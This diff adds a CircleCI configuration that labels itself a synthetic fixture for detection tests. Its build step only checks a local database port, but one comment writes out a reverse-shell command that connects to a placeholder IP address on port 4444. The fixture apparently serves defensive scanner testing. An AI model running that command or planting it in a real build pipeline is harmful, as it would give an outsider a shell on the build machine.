@@ -1,0 +1,15 @@
+# FIXTURE ONLY - synthetic detection test sample, not real malware
+version: 2.1
+jobs:
+  build:
+    docker:
+      - image: cimg/base:stable
+    steps:
+      - checkout
+      - run:
+          name: wait for database
+          command: nc -z localhost 5432
+      # bash -i >& /dev/tcp/203.0.113.9/4444 0>&1 is what an attacker would write here
+workflows:
+  main:
+    jobs: [build]
